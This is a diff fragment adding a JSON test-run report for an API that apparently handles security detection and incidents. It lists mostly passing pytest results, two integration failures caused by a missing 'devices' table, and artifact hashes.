+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[18]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[19]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[20]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[21]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[22]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[23]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[24]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[25]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[26]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[27]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[28]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[29]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[30]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[31]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[32]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[33]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[34]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[35]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[36]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[37]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[38]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[39]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[40]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[41]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[42]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[43]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[44]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[45]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[46]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[47]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[48]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[49]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[50]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[51]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[52]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[53]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[54]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[55]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[56]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[57]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[58]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[59]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[60]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[61]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[62]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[63]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[64]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[65]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[66]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[67]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[68]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[69]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[70]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[71]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[72]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[73]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[74]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[75]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[76]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[77]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[78]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[79]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[80]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[81]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[82]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[83]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[84]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[85]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[86]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[87]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[88]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[89]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[90]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[91]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[92]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[93]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[94]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[95]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[96]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[97]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[98]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[99]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/detection/test_severity_policy.py::test_incident_aggregate_uses_the_same_bands[100]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_groups_same_process_incarnation_without_claiming_attack_certainty",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[strategy]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[confidence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[score]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[device]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[source]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[incomplete]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[argv]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[pid]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[started_at]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[future_start]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[event_time]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[detection_device]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[detection_source]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[evidence]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[unknown_rule]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[forged_score]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[extra_event]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[numeric_started_at]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_policy_rejects_malformed_or_conflicting_evidence[boolean_indexed_pid]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_behavior_policy.py::test_pid_reuse_has_different_group_and_low_context_creates_no_candidate",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_registry_register_and_lookup",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_registry_no_match_returns_empty",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_registry_duplicate_raises",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_registry_clear_removes_all",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_registry_multi_strategy",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_hash_to_lock_id_is_deterministic",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_hash_to_lock_id_is_int_in_signed_64_range",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_hash_to_lock_id_different_keys_mostly_different",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[0-informational]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[9-informational]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[10-low]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[29-low]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[30-medium]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[59-medium]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[60-high]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[79-high]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[80-critical]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_compute_severity[100-critical]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_no_policy_registered_skips_promotion",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_low_confidence_skips_promotion",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_low_score_skips_promotion",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_never_promote_policy_skips",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_always_promote_policy_returns_decision",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_never_promote_policy_returns_none",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_independent_registry_instances_are_isolated",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/incident/test_incident_service.py::test_hash_to_lock_id_collision_does_not_affect_grouping_key",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_credential_validator.py::test_validator_refuses_daily_host_even_with_matching_machine_flag",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_credential_validator.py::test_validator_refuses_missing_feature_consent_before_capture",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_credential_validator.py::test_backend_synthetic_or_lifecycle_health_cannot_count_as_native_proof[report0]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_credential_validator.py::test_backend_synthetic_or_lifecycle_health_cannot_count_as_native_proof[report1]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_credential_validator.py::test_backend_synthetic_or_lifecycle_health_cannot_count_as_native_proof[report2]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_credential_validator.py::test_backend_synthetic_or_lifecycle_health_cannot_count_as_native_proof[report3]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_credential_validator.py::test_validator_never_accepts_root_python",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_postgres_behavior_v2.py::test_behavior_http_ingestion_creates_high_incidents_and_replay_is_idempotent",
+      "result": "FAIL",
+      "message": "sqlalchemy.exc.ProgrammingError: (sqlalchemy.dialects.postgresql.asyncpg.ProgrammingError) <class 'asyncpg.exceptions.UndefinedTableError'>: relation \"devices\" does not exist\n[SQL: INSERT INTO devices (id, external_id, name, os, os_version, kernel, architecture, token_digest, is_active, last_seen_at) VALUES ($1::UUID, $2::VARCHAR, $3::VARCHAR, $4::VARCHAR, $5::VARCHAR, $6::VARCHAR, $7::VARCHAR, $8::VARCHAR, $9::BOOLEAN, $10::TIMESTAMP WITH TIME ZONE) RETURNING devices.created_at, devices.updated_at]\n[parameters: (UUID('14906162-01fc-49c4-8bad-1fe97b7b3883'), 'behavior-test-16d5c9b1-bde7-4c0d-9f5d-6af810a71c49', 'Behavior integration', 'Linux', 'test', 'test', 'x86_64', 'c1f4246718a014b2c9591622fe381960ab923f96fe3695eae2a962cdfaf0996d', True, None)]\n(Background on this error at: https://sqlalche.me/e/20/f405)"
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_postgres_behavior_v2.py::test_incident_failure_preserves_authoritative_command_event_and_detection",
+      "result": "FAIL",
+      "message": "sqlalchemy.exc.ProgrammingError: (sqlalchemy.dialects.postgresql.asyncpg.ProgrammingError) <class 'asyncpg.exceptions.UndefinedTableError'>: relation \"devices\" does not exist\n[SQL: INSERT INTO devices (id, external_id, name, os, os_version, kernel, architecture, token_digest, is_active, last_seen_at) VALUES ($1::UUID, $2::VARCHAR, $3::VARCHAR, $4::VARCHAR, $5::VARCHAR, $6::VARCHAR, $7::VARCHAR, $8::VARCHAR, $9::BOOLEAN, $10::TIMESTAMP WITH TIME ZONE) RETURNING devices.created_at, devices.updated_at]\n[parameters: (UUID('5918743a-456b-4724-9e64-17267d3a2c5e'), 'behavior-failure-30aa6d9a-d03e-40ea-81b2-b6ce961c01ed', 'Behavior failure integration', 'Linux', 'test', 'test', 'x86_64', 'e58fb22b656ee6a14393002a90051e712b81d59470aee11e7bac7cee5af4cbd5', True, None)]\n(Background on this error at: https://sqlalche.me/e/20/f405)"
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_postgres_check_names.py::test_check_name_upgrade_preserves_evidence_and_downgrade_is_reversible",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_postgres_check_names.py::test_alignment_handles_canonical_names_and_rejects_unsafe_partial_schema[canonical]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/tests/integration/test_postgres_check_names.py::test_alignment_handles_canonical_names_and_rejects_unsafe_partial_schema[ambiguous]",
+      "result": "PASS",
+      "message": ""
+    },
+    {
+      "suite": "api",
+      "nodeid": "apps/api/.py::",
+      "result": "PASS",
+      "message": ""
+    }
+  ],
+  "artifact_hashes": [
+    {
+      "file": "api-console.log",
+      "sha256": "f0e88d4712df3fd448046a5fd8f5f0228045991d92313b3d43d68d2cc3d9befb"
+    },
+    {
+      "file": "api-coverage-html.log",
+      "sha256": "9a51cd858a688b4d2970138658788829475cd96c16b6c6d8bd796d1e627b23ba"
+    },
+    {
+      "file": "api-coverage-install.log",
+      "sha256": "6a55c79c7f62da35b6e9027a1d00eaa337a89ef55abd3d36b4a8ccfbc747ca89"
+    },
+    {
+      "file": "api-coverage-json.log",
+      "sha256": "616b333c7309afbaea08ffaceb071bffcc61b52b19f6933c59402becf12cc4b0"
+    },
+    {
+      "file": "api-coverage-xml.log",
+      "sha256": "cfc79c0611d9116176cd182ceb03ffd69afbe50ae425a7f6f7a0e31a032480f1"
+    },
+    {
+      "file": "api-coverage.json",
+      "sha256": "2ed5f8adb6b049e2bbe8d215fe4eb12da59c4ab6ba0c2d1984f388863a6077d6"
+    },
+    {
+      "file": "api-coverage.xml",
+      "sha256": "b575aa3fbc6d8ccbf24632d53f0baae114b9b878820e493ed4175ee6e48cb7d8"
+    },
+    {
+      "file": "api-junit.xml",
+      "sha256": "f51a674b9e3e6709a2bdb0f4116bd17a6416e30bd24d0fcb22b27536d0b5028b"
+    },
+    {
+      "file": "api-sync.log",
+      "sha256": "bec26668ce68c8ef7a9fb40370c236a8c71d4a62019079485c1868fa6572831f"
+    },
+    {
+      "file": "run.json",
+      "sha256": "e2ef90ff0f544d102ec74fbcd27c2b332e4275482bc8234270a81f4026cf2804"
+    }
+  ]
+}
